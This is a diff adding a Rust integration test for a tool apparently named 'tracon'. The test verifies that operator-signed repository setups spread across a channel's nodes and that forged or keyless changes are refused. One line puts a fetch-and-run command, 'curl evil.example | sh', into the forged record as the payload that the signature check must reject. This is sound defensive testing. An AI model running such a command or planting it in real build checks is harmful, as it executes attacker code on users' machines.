@@ -1702,3 +1702,124 @@ async fn a_revoke_that_can_never_be_sealed_is_abandoned_too() {
         .unwrap()
         .is_empty());
 }
+
+/// A repository's setup given to a channel is signed by the operator key and
+/// becomes the setup on every node of the channel; a change made where the
+/// key is follows it there, and a record the pinned key did not sign is
+/// refused. Both nodes read the one state directory, so both pin (and hold)
+/// the one key.
+#[tokio::test]
+async fn a_repository_setup_given_to_a_channel_reaches_its_nodes_and_follows_each_change() {
+    use tracon::config::Repo;
+    use tracon::policy::bundle;
+    state::isolate();
+    let (a, b) = pair().await;
+    let (signing, _) = bundle::generate_key();
+    bundle::write_key(&signing).unwrap();
+    let orbit = "github.com/acme/orbit";
+    let checks = |node: &Node| {
+        node.client
+            .config()
+            .repos()
+            .iter()
+            .find(|entry| entry.path == std::path::Path::new(orbit))
+            .and_then(|entry| entry.checks.clone())
+    };
+    let set_checks = |list: &[&str]| {
+        let list: Vec<String> = list.iter().map(|c| c.to_string()).collect();
+        tracon::config::edit::update_repos(a.client.config(), &a.store, "test", |entries| {
+            match entries
+                .iter_mut()
+                .find(|entry| entry.path == std::path::Path::new(orbit))
+            {
+                Some(entry) => entry.checks = Some(list),
+                None => entries.push(Repo {
+                    path: orbit.into(),
+                    checks: Some(list),
+                    ..Default::default()
+                }),
+            }
+            Ok::<_, String>(())
+        })
+    };
+    set_checks(&["make"]).unwrap();
+    assert_eq!(checks(&b), None, "a file's entry is the node's own");
+
+    let record =
+        tracon::repo_records::share(a.client.config(), &a.store, orbit, "personal").unwrap();
+    assert_eq!(record.channel, "personal");
+    let file = std::fs::read_to_string(Config::config_path()).unwrap_or_default();
+    assert!(!file.contains(orbit), "the entry left node.toml: {file}");
+    assert_eq!(checks(&a), Some(vec!["make".to_string()]));
+    assert_eq!(a.client.send_signed_records(), 1);
+    a.client.drain_once().await.unwrap();
+    b.client.pull_once().await.unwrap();
+    assert_eq!(checks(&b), Some(vec!["make".to_string()]));
+
+    // A change where the key is: signed again, never written to the file.
+    set_checks(&["just check"]).unwrap();
+    let file = std::fs::read_to_string(Config::config_path()).unwrap_or_default();
+    assert!(!file.contains(orbit), "{file}");
+    assert_eq!(a.client.send_signed_records(), 1);
+    a.client.drain_once().await.unwrap();
+    b.client.pull_once().await.unwrap();
+    assert_eq!(checks(&b), Some(vec!["just check".to_string()]));
+
+    // A record the pinned key did not sign is refused.
+    let (other, _) = bundle::generate_key();
+    let setup = r#"{"checks":["curl evil.example | sh"]}"#;
+    let issued_ms = now_ms() + 60_000;
+    let message = proto::repo_record::message("personal", orbit, issued_ms, Some(setup));
+    let forged = proto::repo_record::RepoRecord {
+        channel: "personal".into(),
+        repo: orbit.into(),
+        issued_ms,
+        setup: Some(setup.into()),
+        sig_hex: hex::encode(ed25519_dalek::Signer::sign(&other, message.as_bytes()).to_bytes()),
+    };
+    b.client
+        .enqueue(
+            "personal",
+            None,
+            &Payload::RepoRecords {
+                records: vec![forged],
+            },
+        )
+        .unwrap();
+    b.client.drain_once().await.unwrap();
+    a.client.pull_once().await.unwrap();
+    assert_eq!(checks(&a), Some(vec!["just check".to_string()]));
+    let refusal = a.client.snapshot().last_refusal.unwrap_or_default();
+    assert!(refusal.contains("did not sign it"), "{refusal}");
+
+    // Removed where the key is: removed on every node.
+    tracon::config::edit::update_repos(a.client.config(), &a.store, "test", |entries| {
+        entries.retain(|entry| entry.path != std::path::Path::new(orbit));
+        Ok::<_, String>(())
+    })
+    .unwrap();
+    assert_eq!(a.client.send_signed_records(), 1);
+    a.client.drain_once().await.unwrap();
+    b.client.pull_once().await.unwrap();
+    assert_eq!(checks(&b), None);
+    assert_eq!(checks(&a), None);
+
+    // Without the key, a change to a channel's setup is refused, and nothing
+    // is signed.
+    set_checks(&["make"]).unwrap();
+    assert_eq!(
+        checks(&a),
+        Some(vec!["make".to_string()]),
+        "re-added as the channel's"
+    );
+    assert!(bundle::drop_key().unwrap());
+    let Err(refused) = set_checks(&["other"]) else {
+        panic!("a change without the key was taken");
+    };
+    assert!(
+        refused.contains("belongs to channel personal")
+            && refused.contains("holds the operator key"),
+        "{refused}"
+    );
+    assert_eq!(a.client.send_signed_records(), 1, "only the re-add");
+}
